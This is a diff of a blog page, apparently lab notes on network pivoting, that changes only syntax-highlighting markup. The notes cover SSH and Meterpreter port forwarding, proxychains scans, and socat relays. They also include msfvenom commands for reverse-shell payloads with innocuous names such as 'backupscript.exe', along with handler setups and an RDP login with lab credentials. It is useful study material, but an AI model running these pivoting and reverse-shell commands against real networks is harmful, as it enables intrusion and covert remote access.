@@ -223,11 +223,11 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <li>The Nmap output shows that the SSH port is open. To access the MySQL service, we can either SSH into the server and access MySQL from inside the Ubuntu server, or we can port forward it to our localhost on port 1234 and access it locally. A benefit of accessing it locally is if we want to execute a remote exploit on the MySQL service, we won't be able to do it without port forwarding. This is due to MySQL being hosted locally on the Ubuntu server on port 3306.</li>
 <li>We'll use ssh to portforward the mysql service.Add <code>-N</code> to make it non verbose,Syntax-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ssh <span class="attr">-N</span> <span class="attr">-L</span> [attacker<span class="string">&#x27;s port]:localhost:[internal service port] ubuntu@10.129.202.64</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">ssh <span class="hljs-attr">-N</span> <span class="hljs-attr">-L</span> [attacker<span class="hljs-string">&#x27;s port]:localhost:[internal service port] ubuntu@10.129.202.64</span><br></code></pre></td></tr></table></figure>
 <ul>
 <li>Forwarding multiple ports-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ssh <span class="attr">-N</span> <span class="attr">-L</span> [attacker<span class="string">&#x27;s port]:localhost:[internal service port] -L [attacker&#x27;</span>s port]:localhost:[internal service port] ubuntu@10.129.202.64</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">ssh <span class="hljs-attr">-N</span> <span class="hljs-attr">-L</span> [attacker<span class="hljs-string">&#x27;s port]:localhost:[internal service port] -L [attacker&#x27;</span>s port]:localhost:[internal service port] ubuntu@10.129.202.64<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/862c42e8-c15d-4ebe-aff3-5d0124f91075'><img src="https://github.com/user-attachments/assets/862c42e8-c15d-4ebe-aff3-5d0124f91075" alt="image"></p>
 <hr>
 <h3 id="setting-up-for-pivot"><a href="#setting-up-for-pivot" class="headerlink" title="setting-up-for-pivot"></a>Setting up for pivot-:</h3>
@@ -259,12 +259,12 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <li>Whatever data you send here will be broadcasted to the entire network (172.16.5.0/23) over SSH.</li>
 <li>SSH syntax-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ssh <span class="attr">-fND</span> 9050 ubuntu@10.129.202.64</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">ssh <span class="hljs-attr">-fND</span> 9050 ubuntu@10.129.202.64<br></code></pre></td></tr></table></figure>
 <ul>
 <li>After setting up dynamic port forwarding, a tool like proxychains is required which is capable of redirecting TCP connections through TOR, SOCKS, and HTTP/HTTPS proxy servers and also allows us to chain multiple proxy servers together.Using proxychains, we can hide the IP address of the requesting host as well since the receiving host will only see the IP of the pivot host. Proxychains is often used to force an application's TCP traffic to go through hosted proxies like SOCKS4/SOCKS5, TOR, or HTTP/HTTPS proxies.</li>
 <li>To inform proxychains to use port 9050,you have to make a configuration.Add to <code>/etc/proxychains.conf</code>-:</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">socks4 127.0.0.1 9050</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs conf">socks4 127.0.0.1 9050<br></code></pre></td></tr></table></figure>
 <ul>
 <li>Confirm it-:</li>
 </ul>
@@ -272,26 +272,26 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <ul>
 <li>Using proxychains with nmap-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">proxychains nmap <span class="attr">-sn</span> 172.16.5.1-200</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">proxychains nmap <span class="hljs-attr">-sn</span> 172.16.5.1-200<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/baa1e850-0471-4bf4-9eba-cee330cfd139'><img src="https://github.com/user-attachments/assets/baa1e850-0471-4bf4-9eba-cee330cfd139" alt="image"></p>
 <ul>
 <li>This part of packing all your Nmap data using proxychains and forwarding it to a remote server is called SOCKS tunneling. One more important note to remember here is that we can only perform a full TCP connect scan over proxychains. The reason for this is that proxychains cannot understand partial packets. If you send partial packets like half connect scans, it will return incorrect results. We also need to make sure we are aware of the fact that host-alive checks may not work against Windows targets because the Windows Defender firewall blocks ICMP requests (traditional pings) by default.Enumerating windows host-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">proxychains nmap <span class="attr">-v</span> <span class="attr">-Pn</span> <span class="attr">-sT</span> 172.16.5.19 </span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">proxychains nmap <span class="hljs-attr">-v</span> <span class="hljs-attr">-Pn</span> <span class="hljs-attr">-sT</span> 172.16.5.19 <br></code></pre></td></tr></table></figure>
 <p>or</p>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">proxychains nmap <span class="attr">-sVT</span> 172.16.5.19 <span class="attr">-Pn</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">proxychains nmap <span class="hljs-attr">-sVT</span> 172.16.5.19 <span class="hljs-attr">-Pn</span><br></code></pre></td></tr></table></figure>
 <hr>
 <h3 id="using-proxychains-with-metasploit"><a href="#using-proxychains-with-metasploit" class="headerlink" title="using-proxychains-with-metasploit"></a>Using proxychains with Metasploit</h3>
 <hr>
 <ul>
 <li>Syntax-:</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">proxychains msfconsole</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">proxychains msfconsole<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/05efc465-adbf-48e9-824d-6a99de469517'><img src="https://github.com/user-attachments/assets/05efc465-adbf-48e9-824d-6a99de469517" alt="image"></p>
 <ul>
 <li>Use msfconsole module <code>rdp_scanner</code> to check if rdp is running on port <code>3389</code>.</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">search &quot;rdp_scanner&quot;</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs msfconsole">search &quot;rdp_scanner&quot;<br></code></pre></td></tr></table></figure>
 <ul>
 <li>set host with <code>set rhosts &lt;ip&gt;</code></li>
 <li>Run-:</li>
@@ -300,7 +300,7 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <ul>
 <li>Connecting to rdp with xfreerdp-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">proxychains xfreerdp /v:172.16.5.19 /u:victor /p:pass@123</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">proxychains xfreerdp /v:172.16.5.19 /u:victor /p:pass@123<br></code></pre></td></tr></table></figure>
 <ul>
 <li>Running it-:</li>
 </ul>
@@ -322,17 +322,17 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <p>Creating a msfvenom payload-:</p>
 </li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">msfvenom <span class="attr">-p</span> windows/x64/meterpreter/reverse_https lhost= &lt;InternalIPofPivotHost&gt; <span class="attr">-f</span> exe <span class="attr">-o</span> backupscript.exe LPORT=8080</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">msfvenom <span class="hljs-attr">-p</span> windows/x64/meterpreter/reverse_https lhost= &lt;InternalIPofPivotHost&gt; <span class="hljs-attr">-f</span> exe <span class="hljs-attr">-o</span> backupscript.exe LPORT=8080<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/09caec8d-8f58-4ae9-96d0-31eb17c30d6d'><img src="https://github.com/user-attachments/assets/09caec8d-8f58-4ae9-96d0-31eb17c30d6d" alt="image"></p>
 <ul>
 <li>Configure multi handler</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">use exploit/multi/handler</span><br><span class="line">set payload windows/x64/meterpreter/reverse_https</span><br><span class="line">set lhost 0.0.0.0</span><br><span class="line">set lport 8000</span><br><span class="line">run</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs msfconsole">use exploit/multi/handler<br>set payload windows/x64/meterpreter/reverse_https<br>set lhost 0.0.0.0<br>set lport 8000<br>run<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/988bcee2-ae20-43b0-92f1-a5e25e299ebe'><img src="https://github.com/user-attachments/assets/988bcee2-ae20-43b0-92f1-a5e25e299ebe" alt="image"></p>
 <ul>
 <li>Transfer payload to pivot host with scp-:</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">scp filename ubuntu@host:~/</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs ssh">scp filename ubuntu@host:~/<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/ef9a0e0d-a6d3-4a82-8a21-baf3e600c92f'><img src="https://github.com/user-attachments/assets/ef9a0e0d-a6d3-4a82-8a21-baf3e600c92f" alt="image"></p>
 <ul>
 <li>
@@ -346,7 +346,7 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <ul>
 <li>Dynamic port forwarding Syntax-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ssh <span class="attr">-R</span> &lt;InternalIPofPivotHost&gt;:[listening port on internal host]:0.0.0.0:[target-Attacker<span class="string">&#x27;sport] ubuntu@&lt;ipAddressofTarget&gt; -vN</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">ssh <span class="hljs-attr">-R</span> &lt;InternalIPofPivotHost&gt;:[listening port on internal host]:0.0.0.0:[target-Attacker<span class="hljs-string">&#x27;sport] ubuntu@&lt;ipAddressofTarget&gt; -vN</span><br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/b6c2180d-1fa3-4ac9-80f9-ca4631d7d7f9'><img src="https://github.com/user-attachments/assets/b6c2180d-1fa3-4ac9-80f9-ca4631d7d7f9" alt="image"></p>
 <ul>
 <li>Execute payload-:</li>
@@ -363,11 +363,11 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <li>Now let us consider a scenario where we have our Meterpreter shell access on the Ubuntu server (the pivot host), and we want to perform enumeration scans through the pivot host, but we would like to take advantage of the conveniences that Meterpreter sessions bring us. In such cases, we can still create a pivot with our Meterpreter session without relying on SSH port forwarding. We can create a Meterpreter shell for the Ubuntu server with the below command, which will return a shell on our attack host on port 8080.</li>
 <li>Generate a linux reverse shell binary-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">msfvenom <span class="attr">-p</span> linux/x64/meterpreter/reverse_tcp LHOST=[ip] <span class="attr">-f</span> elf <span class="attr">-o</span> backupjob LPORT=8080</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">msfvenom <span class="hljs-attr">-p</span> linux/x64/meterpreter/reverse_tcp LHOST=[ip] <span class="hljs-attr">-f</span> elf <span class="hljs-attr">-o</span> backupjob LPORT=8080<br></code></pre></td></tr></table></figure>
 <ul>
 <li>Set a bash reverse shell on msfconsole-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">use exploit/multi/handler</span><br><span class="line"><span class="built_in">set</span> lhost 0.0.0.0</span><br><span class="line"><span class="built_in">set</span> lport 8080</span><br><span class="line"><span class="built_in">set</span> payload linux/x64/meterpreter/reverse_tcp</span><br><span class="line">run</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs bash">use exploit/multi/handler<br><span class="hljs-built_in">set</span> lhost 0.0.0.0<br><span class="hljs-built_in">set</span> lport 8080<br><span class="hljs-built_in">set</span> payload linux/x64/meterpreter/reverse_tcp<br>run<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/b6d3ec1d-9ca2-461a-92db-8b55387603ee'><img src="https://github.com/user-attachments/assets/b6d3ec1d-9ca2-461a-92db-8b55387603ee" alt="image"></p>
 <ul>
 <li>Shell</li>
@@ -382,25 +382,25 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <ul>
 <li>We know that the Windows target is on the 172.16.5.0/23 network. So assuming that the firewall on the Windows target is allowing ICMP requests, we would want to perform a ping sweep on this network. We can do that using Meterpreter with the ping_sweep module, which will generate the ICMP traffic from the Ubuntu host to the network 172.16.5.0/23.</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">run post/multi/gather/ping_sweep RHOSTS=172.16.5.0/23</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs msfconsole">run post/multi/gather/ping_sweep RHOSTS=172.16.5.0/23<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/83dac346-649e-4515-b3f9-7e6eab0a230a'><img src="https://github.com/user-attachments/assets/83dac346-649e-4515-b3f9-7e6eab0a230a" alt="image"></p>
 <ul>
 <li>Ping sweep with Linux-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">for</span> i <span class="keyword">in</span> &#123;1..254&#125; ;<span class="keyword">do</span> (ping <span class="attr">-c</span> 1 172.16.5.<span class="variable">$i</span> | grep <span class="string">&quot;bytes from&quot;</span> &amp;) ;<span class="keyword">done</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-keyword">for</span> i <span class="hljs-keyword">in</span> &#123;1..254&#125; ;<span class="hljs-keyword">do</span> (ping <span class="hljs-attr">-c</span> 1 172.16.5.<span class="hljs-variable">$i</span> | grep <span class="hljs-string">&quot;bytes from&quot;</span> &amp;) ;<span class="hljs-keyword">done</span><br></code></pre></td></tr></table></figure>
 <ul>
 <li>CMD-:</li>
 </ul>
-<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">for</span> /L %i <span class="keyword">in</span> (<span class="number">1</span> <span class="number">1</span> <span class="number">254</span>) <span class="keyword">do</span> <span class="built_in">ping</span> <span class="number">172</span>.<span class="number">16</span>.<span class="number">5</span>.%i -n <span class="number">1</span> -w <span class="number">100</span> | <span class="built_in">find</span> &quot;Reply&quot;</span><br></pre></td></tr></table></figure>
+<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs cmd"><span class="hljs-keyword">for</span> /L %i <span class="hljs-keyword">in</span> (<span class="hljs-number">1</span> <span class="hljs-number">1</span> <span class="hljs-number">254</span>) <span class="hljs-keyword">do</span> <span class="hljs-built_in">ping</span> <span class="hljs-number">172</span>.<span class="hljs-number">16</span>.<span class="hljs-number">5</span>.%i -n <span class="hljs-number">1</span> -w <span class="hljs-number">100</span> | <span class="hljs-built_in">find</span> &quot;Reply&quot;<br></code></pre></td></tr></table></figure>
 <ul>
 <li>Powershell-:</li>
 </ul>
-<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="number">1</span>..<span class="number">254</span> | % &#123;<span class="string">&quot;172.16.5.<span class="variable">$</span>(<span class="variable">$_</span>): <span class="variable">$</span>(Test-Connection -count 1 -comp 172.15.5.<span class="variable">$</span>(<span class="variable">$_</span>) -quiet)&quot;</span>&#125;</span><br></pre></td></tr></table></figure>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs powershell"><span class="hljs-number">1</span>..<span class="hljs-number">254</span> | % &#123;<span class="hljs-string">&quot;172.16.5.<span class="hljs-variable">$</span>(<span class="hljs-variable">$_</span>): <span class="hljs-variable">$</span>(Test-Connection -count 1 -comp 172.15.5.<span class="hljs-variable">$</span>(<span class="hljs-variable">$_</span>) -quiet)&quot;</span>&#125;<br></code></pre></td></tr></table></figure>
 <ul>
 <li>There could be scenarios when a host's firewall blocks ping (ICMP), and the ping won't get us successful replies. In these cases, we can perform a TCP scan on the 172.16.5.0/23 network with Nmap. Instead of using SSH for port forwarding, we can also use Metasploit's post-exploitation routing module socks_proxy to configure a local proxy on our attack host. We will configure the SOCKS proxy for SOCKS version 4a. This SOCKS configuration will start a listener on port 9050 and route all the traffic received via our Meterpreter session.</li>
 <li>Configuring the SOCKS4 proxy-:</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">use auxiliary/server/socks_proxy</span><br><span class="line">set SRVPORT 9050</span><br><span class="line">set SRVHOST 0.0.0.0</span><br><span class="line">set version 4a</span><br><span class="line">run</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs msfconsole">use auxiliary/server/socks_proxy<br>set SRVPORT 9050<br>set SRVHOST 0.0.0.0<br>set version 4a<br>run<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/b09a0765-cc4f-4c0e-a958-b04ee668ab6f'><img src="https://github.com/user-attachments/assets/b09a0765-cc4f-4c0e-a958-b04ee668ab6f" alt="image"></p>
 <ul>
 <li>Check if it is running with <code>jobs</code>-:</li>
@@ -409,25 +409,25 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <ul>
 <li>Configure proxychains later[/etc/proxychains.conf]-:</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">socks4   127.0.0.1 9050</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs conf">socks4   127.0.0.1 9050<br></code></pre></td></tr></table></figure>
 <ul>
 <li>Use the <code>post/multi/manage/autoroute</code> module from Metasploit to add routes for the 172.16.5.0 subnet and then route all our proxychains traffic.-:</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">use post/multi/manage/autoroute</span><br><span class="line">set SESSION 1</span><br><span class="line">set SUBNET 172.16.5.0</span><br><span class="line">run</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs msfconsole">use post/multi/manage/autoroute<br>set SESSION 1<br>set SUBNET 172.16.5.0<br>run<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/a21f4247-7398-4bd0-99dc-19c6b8da410b'><img src="https://github.com/user-attachments/assets/a21f4247-7398-4bd0-99dc-19c6b8da410b" alt="image"></p>
 <ul>
 <li>You can also autoroute by using the command below.</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">run autoroute -s 172.16.5.0/23</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">run autoroute -s 172.16.5.0/23<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/44d572ae-f22a-48e1-83dc-f1ce963349eb'><img src="https://github.com/user-attachments/assets/44d572ae-f22a-48e1-83dc-f1ce963349eb" alt="image"></p>
 <ul>
 <li>List active routes with</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">run autoroute -p</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs msfconsole">run autoroute -p<br></code></pre></td></tr></table></figure>
 <ul>
 <li>Testing the functionality-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">proxychains nmap 172.16.5.19 <span class="attr">-p3389</span> <span class="attr">-sT</span> <span class="attr">-v</span> <span class="attr">-Pn</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">proxychains nmap 172.16.5.19 <span class="hljs-attr">-p3389</span> <span class="hljs-attr">-sT</span> <span class="hljs-attr">-v</span> <span class="hljs-attr">-Pn</span><br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/40593f05-9cff-4fa2-974d-22f4daa9b596'><img src="https://github.com/user-attachments/assets/40593f05-9cff-4fa2-974d-22f4daa9b596" alt="image"></p>
 <hr>
 <h3 id="port-forwarding-with-metasploit"><a href="#port-forwarding-with-metasploit" class="headerlink" title="port-forwarding-with-metasploit"></a>Port forwarding with metasploit</h3>
@@ -436,7 +436,7 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <li>Port forwarding can also be accomplished using Meterpreter's portfwd module. We can enable a listener on our attack host and request Meterpreter to forward all the packets received on this port via our Meterpreter session to a remote host on the 172.16.5.0/23 network.</li>
 <li>Create a local tcp portforward with portfwd-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">portfwd add <span class="attr">-l</span> &lt;attacker<span class="string">&#x27;s port&gt; -p &lt;remote port&gt; -r &lt;remote host&gt;</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">portfwd add <span class="hljs-attr">-l</span> &lt;attacker<span class="hljs-string">&#x27;s port&gt; -p &lt;remote port&gt; -r &lt;remote host&gt;</span><br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/d608b6f8-de7d-4f20-87d2-65758018e8a2'><img src="https://github.com/user-attachments/assets/d608b6f8-de7d-4f20-87d2-65758018e8a2" alt="image"></p>
 <ul>
 <li>Connect with xfreerdp-:</li>
@@ -450,15 +450,15 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <li>We can create a reverse port forward on our existing shell from the previous scenario using the below command. This command forwards all connections on port 1234 running on the Ubuntu server to our attack host on local port (-l) 8081. We will also configure our listener to listen on port 8081 for a Windows shell.</li>
 <li>Syntax-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">portfwd add <span class="attr">-R</span> <span class="attr">-l</span> 8081 <span class="attr">-p</span> 1234 <span class="attr">-L</span> 10.10.14.18</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">portfwd add <span class="hljs-attr">-R</span> <span class="hljs-attr">-l</span> 8081 <span class="hljs-attr">-p</span> 1234 <span class="hljs-attr">-L</span> 10.10.14.18<br></code></pre></td></tr></table></figure>
 <ul>
 <li>Generate a windows/reverse_tcp  payload-:</li>
 </ul>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">msfvenom <span class="attr">-p</span> windows/x64/meterpreter/reverse_tcp LHOST=172.16.5.129 <span class="attr">-f</span> exe <span class="attr">-o</span> backupscript.exe LPORT=1234</span><br></pre></td></tr></table></figure>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">msfvenom <span class="hljs-attr">-p</span> windows/x64/meterpreter/reverse_tcp LHOST=172.16.5.129 <span class="hljs-attr">-f</span> exe <span class="hljs-attr">-o</span> backupscript.exe LPORT=1234<br></code></pre></td></tr></table></figure>
 <ul>
 <li>Set a windows msf reverse shell-:</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">use exploit/multi/handler</span><br><span class="line">set payload windows/x64/meterpreter/reverse_tcp</span><br><span class="line">set lhost 0.0.0.0</span><br><span class="line">set lport 8081</span><br><span class="line">run</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">use exploit/multi/handler<br>set payload windows/x64/meterpreter/reverse_tcp<br>set lhost 0.0.0.0<br>set lport 8081<br>run<br></code></pre></td></tr></table></figure>
 <ul>
 <li>Activate the shell on the rdp session</li>
 </ul>
@@ -469,13 +469,13 @@ document.addEventListener("pjax:complete", reset);reset()})</script><meta name="
 <li>Socat is a bidirectional relay tool that can create pipe sockets between 2 independent network channels without needing to use SSH tunneling. It acts as a redirector that can listen on one host and port and forward that data to another IP address and port. We can start Metasploit's listener using the same command mentioned in the last section on our attack host, and we can start socat on the Ubuntu server.</li>
 <li>Set on compromised pivot host-:</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">socat TCP4-LISTEN:[listening port on compromised&#x27;s host],fork TCP4:[attacker&#x27;sip]:[attacker&#x27;sport]</span><br><span class="line">socat TCP4-LISTEN:8080,fork TCP4:10.10.14.18:80</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">socat TCP4-LISTEN:[listening port on compromised&#x27;s host],fork TCP4:[attacker&#x27;sip]:[attacker&#x27;sport]<br>socat TCP4-LISTEN:8080,fork TCP4:10.10.14.18:80<br></code></pre></td></tr></table></figure>
 <p class='item-img' data-src='https://github.com/user-attachments/assets/62a7d0b6-a8fd-4870-a106-19b59e54b40a'><img src="https://github.com/user-attachments/assets/62a7d0b6-a8fd-4870-a106-19b59e54b40a" alt="image"></p>
 <ul>
